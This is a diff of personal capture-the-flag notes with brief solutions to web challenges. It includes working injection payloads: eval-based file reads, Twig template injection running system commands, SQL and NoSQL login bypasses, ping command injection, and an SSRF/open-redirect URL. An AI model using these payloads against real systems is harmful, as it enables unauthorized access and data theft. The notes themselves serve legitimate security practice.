@@ -12,13 +12,41 @@
 
     View page source to see secret used for JWT. 
 
+3. Flag command 
+
+    Source code given => app fetches stuff from `/api/options` 
+
+    Navigating to `/api/options` reveals secret command needed. 
+
+4. JScalc 
+
+    Source code given => app uses `eval()` to process user inputs 
+
+    Use `require(‘fs’).readFileSync(‘/flag.txt’, ‘utf-8’)` to get flag. 
+
+5. Proxy as a service 
+
+    Source code given => see `f'http://{SITE_NAME}{url}'` => try open redirect with '@' 
+
+    Some URLs blocked, so GET `http://{{IP}}/?url=@0.0.0.0:1337/debug/environment`. 
+
 ---- 
 
-### Template injection 
+### Directory & endpoint enumeration 
+
+1. Baby Ngnixatsu 
+
+    When unable to find anything, always try gobuster | feroxbuster | ffuf. 
+
+    Browse around, click on things to see `/config/N`, then click around more to discover `/storage` hidden path. 
+
+---- 
+
+### Template injections 
 
 1. Baby bonechewercon 
 
-    Source code given => see Twig => try `{{['cat /flag']|filter('system')}}` 
+    Source code given => see Twig => try `{{['cat /flag']|filter('system')}}`. 
 
 ---- 
 
@@ -26,11 +54,21 @@
 
 1. Sanitize 
 
-    Use `admin' OR 1=1 -- ` and any password 
+    Use `admin' OR 1=1 -- ` and any password. 
 
 2. Looking glass 
 
-    Ping `10.20.30.40 ; ls ..` then ping `10.20.30.40 ; cat ../flag.txt` 
+    Ping `10.20.30.40 ; ls ..` then ping `10.20.30.40 ; cat ../flag.txt`. 
+
+---- 
+
+### NoSQL injections 
+
+1. Wild goose hunt 
+
+    Source code given => Mongodb for user creds => try `username=admin&password[$gt]=` 
+
+    See [python exploit](https://infosecwriteups.com/htb-challenge-write-up-wild-goose-hunt-a3e3a20e7b21) used to brute force password. 
 
 ---- 
 
@@ -40,37 +78,7 @@ Baby auth
 
 ---- 
 
-Flag command 
-
-
-
----- 
-
-JScalc 
-
-
-
----- 
-
 Only Hacks 
-
-
-
----- 
-
-Wild Goose Hunt 
-
-
-
----- 
-
-Baby Ngnixatsu 
-
-
-
----- 
-
-Proxy as a service 
 
 
 
